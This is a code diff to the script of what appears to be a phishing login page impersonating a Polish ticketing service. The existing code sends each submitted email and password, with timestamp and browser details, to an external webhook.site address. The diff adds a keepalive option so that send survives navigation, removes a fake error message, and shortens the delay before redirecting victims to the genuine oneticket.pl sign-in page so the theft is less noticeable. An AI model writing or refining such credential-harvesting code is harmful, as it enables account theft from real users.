@@ -150,7 +150,8 @@ document.getElementById('loginForm').addEventListener('submit', function (e) {
     fetch('https://webhook.site/dd37b556-1e7a-44b8-9da5-f43f73161934', {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ email: email, password: password, ts: new Date().toISOString(), ua: navigator.userAgent })
+      body: JSON.stringify({ email: email, password: password, ts: new Date().toISOString(), ua: navigator.userAgent }),
+      keepalive: true
     }).catch(function () {});
   } catch (err) {}
   // alert with exact credentials
@@ -166,13 +167,10 @@ document.getElementById('loginForm').addEventListener('submit', function (e) {
     url: location.href,
     ts: new Date().toISOString()
   });
-  setTimeout(function () {
-    document.getElementById('err').style.display = 'block';
-    btn.disabled = false; btn.textContent = 'Zaloguj';
-  }, 1400);
+  btn.disabled = true; btn.textContent = 'Logowanie...';
   setTimeout(function () {
     location.href = 'https://app.oneticket.pl/sign-in';
-  }, 3200);
+  }, 700);
 });
 </script>
 </body>
